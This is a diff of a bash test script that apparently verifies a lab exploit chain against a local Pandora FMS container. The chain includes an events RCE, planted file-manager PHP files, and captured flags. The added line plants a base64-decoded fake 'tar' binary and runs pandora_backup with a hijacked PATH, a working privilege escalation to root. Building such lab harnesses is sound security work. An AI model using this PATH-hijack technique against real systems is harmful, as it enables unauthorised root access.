@@ -8,8 +8,8 @@ base="http://127.0.0.1:18081/pandora_console"
 cleanup() {
   if [[ -n "$tunnel_pid" ]]; then kill "$tunnel_pid" 2>/dev/null || true; wait "$tunnel_pid" 2>/dev/null || true; fi
   docker exec "$container" sh -c "sed -i '/$key_comment/d' /home/matt/.ssh/authorized_keys 2>/dev/null || true" >/dev/null 2>&1 || true
-  docker exec "$container" rm -f /tmp/ttp-pandora-events-rce /tmp/ttp-pandora-path-uid /tmp/ttp-pandora-root-flag /var/www/pandora/pandora_console/images/ttp-pandora-filemanager-check.php /var/www/pandora/pandora_console/images/ttp-pandora-filemanager-route.php /home/matt/bin/tar >/dev/null 2>&1 || true
-  docker exec "$container" rmdir /home/matt/bin >/dev/null 2>&1 || true
+  docker exec "$container" rm -f /tmp/ttp-pandora-events-rce /tmp/ttp-pandora-path-uid /tmp/ttp-pandora-root-flag /var/www/pandora/pandora_console/images/ttp-pandora-filemanager-check.php /var/www/pandora/pandora_console/images/ttp-pandora-filemanager-route.php /home/matt/bin/tar /home/matt/filemanager-bin/tar >/dev/null 2>&1 || true
+  docker exec "$container" rmdir /home/matt/bin /home/matt/filemanager-bin >/dev/null 2>&1 || true
   rm -rf "$tmp"
 }
 trap cleanup EXIT
@@ -227,7 +227,7 @@ ssh "${ssh_filemanager_opts[@]}" matt@127.0.0.1 \
 awk '$1=="NoNewPrivs:" && $2=="0" {found=1} END {exit !found}' "$tmp/filemanager-ssh"
 grep -Fq 'TTP{pandora_matt_742_3f9d0a6c7b2e1d85}' "$tmp/filemanager-ssh"
 ssh "${ssh_filemanager_opts[@]}" matt@127.0.0.1 \
-  "PATH=/home/matt/bin:/usr/bin:/bin /usr/bin/pandora_backup" > "$tmp/filemanager-backup"
+  "mkdir -p /home/matt/filemanager-bin && printf '%s' '$fake_tar' | base64 -d > /home/matt/filemanager-bin/tar && chmod 0755 /home/matt/filemanager-bin/tar && PATH=/home/matt/filemanager-bin:/usr/bin:/bin /usr/bin/pandora_backup" > "$tmp/filemanager-backup"
 grep -Fq 'Backup successful!' "$tmp/filemanager-backup"
 grep -Fq 'FAKE_TAR_UID=0' "$tmp/filemanager-backup"
 grep -Fq 'TTP{pandora_root_742_8a6c1d3e9f2b7054}' "$tmp/filemanager-backup"
